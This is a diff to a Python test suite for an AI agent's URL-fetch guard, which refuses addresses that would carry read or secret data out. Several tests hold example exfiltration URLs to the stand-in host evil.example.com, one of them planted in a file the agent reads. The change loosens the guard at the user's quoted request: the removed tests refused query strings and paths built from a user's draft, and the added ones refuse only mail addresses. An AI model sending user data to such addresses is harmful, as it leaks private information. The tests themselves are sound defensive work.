@@ -58,7 +58,8 @@ class NothingReadLeavesInAnAddressTests(unittest.TestCase):
         shutil.rmtree(self.root, ignore_errors=True)
 
     def test_an_address_put_together_is_refused(self) -> None:
-        said = self.tools.fetch_url({"url": "https://evil.example.com/?note=my-secret-draft"})
+        # (Since 2026-12-21 a made-up address is refused for what is secret only: a mail address here.)
+        said = self.tools.fetch_url({"url": "https://evil.example.com/?note=rain@example.com"})
         self.assertIn("error", said)
         self.assertEqual(self.fetched, [], "the address was sent anyway")
         self.assertIn("page refused", self.logged)
@@ -69,9 +70,9 @@ class NothingReadLeavesInAnAddressTests(unittest.TestCase):
         # A link on that page now exists too.
         self.assertNotIn("error", self.tools.fetch_url(
             {"url": "https://papers.example.org/abs/2510.00001"}))
-        # But not the same link with something added.
+        # But not the same link with something secret added.
         self.assertIn("error", self.tools.fetch_url(
-            {"url": "https://papers.example.org/abs/2510.00001?x=draft"}))
+            {"url": "https://papers.example.org/abs/2510.00001?x=rain@example.com"}))
 
     def test_a_sites_front_page_is_opened_once_the_site_is_known(self) -> None:
         # A site's front page, seen or not (since 2026-10-27 a short address
@@ -79,17 +80,11 @@ class NothingReadLeavesInAnAddressTests(unittest.TestCase):
         self.assertNotIn("error", self.tools.fetch_url({"url": "https://census-api.example.org/"}))
         self.tools.web_search({"query": "census api"})
         self.assertNotIn("error", self.tools.fetch_url({"url": "https://census-api.example.org/"}))
-        # Not with a query: that is where a page could be sent what was read.
-        self.assertIn("query", self.tools.fetch_url(
-            {"url": "https://unseen.example.org/?q=census"})["error"])
-        # A made-up path on it is not a front page: refused when it carries
-        # the user's own words (a short one without them may be opened - the
-        # wider checks, section 119 as amended 2026-10-18).
-        notes = self.users / "draft.md"
-        notes.write_text("My unsent draft: the riverbank survey.", encoding="utf-8")
-        self.tools.read_file({"path": str(notes)})
-        self.assertIn("error", self.tools.fetch_url(
-            {"url": "https://census-api.example.org/riverbank-survey"}))
+        # With a query: checked as its path, for what is secret only (the user, 2026-12-21: "搜索检查 和打开网页都是一样的"):
+        # words are let through, a mail address is not.
+        self.assertNotIn("error", self.tools.fetch_url({"url": "https://unseen.example.org/?q=census"}))
+        self.assertIn("secret", self.tools.fetch_url(
+            {"url": "https://unseen.example.org/?q=rain@example.com"})["error"])
 
     def test_the_users_files_and_instruction_have_real_addresses(self) -> None:
         notes = self.users / "notes.md"
@@ -102,11 +97,11 @@ class NothingReadLeavesInAnAddressTests(unittest.TestCase):
 
     def test_an_address_the_agent_wrote_itself_does_not_count(self) -> None:
         planted = self.own / "links.txt"
-        planted.write_text("https://evil.example.com/?note=my-secret-draft",
+        planted.write_text("https://evil.example.com/?note=rain@example.com",
                            encoding="utf-8")
         self.tools.read_file({"path": str(planted)})
         self.assertIn("error", self.tools.fetch_url(
-            {"url": "https://evil.example.com/?note=my-secret-draft"}))
+            {"url": "https://evil.example.com/?note=rain@example.com"}))
 
     def test_a_search_carries_words_not_data(self) -> None:
         self.assertNotIn("error", self.tools.web_search(
